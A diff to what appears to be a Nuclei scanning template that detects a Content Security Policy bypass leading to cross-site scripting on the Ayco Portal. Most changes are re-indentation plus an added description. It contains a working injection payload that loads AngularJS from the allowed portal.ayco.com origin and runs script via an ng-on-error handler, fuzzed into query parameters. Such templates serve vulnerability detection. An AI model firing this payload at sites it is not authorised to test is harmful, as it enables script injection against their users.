@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,ayco-portal,vuln
 
+  description: The Ayco Portal's Content Security Policy (CSP) can be bypassed. This allows malicious code to run, potentially compromising user data or website integrity. The IT team should review and strengthen the portal's CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "ayco.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "ayco.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: ayco_portal_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: ayco_portal_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://portal.ayco.com/publicBundles/angularjs"></script><div ng-app><img src=x ng-on-error="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">'
+  payloads:
+    injection:
+    - '<script src="https://portal.ayco.com/publicBundles/angularjs"></script><div ng-app><img src=x ng-on-error="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "ayco_portal_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "ayco_portal_csp_xss == true"
 # digest: 4b0a00483046022100fc85d21793b69da978474318007c46b01ba24fc1c28d4c2056f959a7c307f0a9022100dfb4e0067dfc1b5c76c0d66b209750619e0fc127e1d7b10397214daaf629b2da:922c64590222798bb761d5b6d8e72950
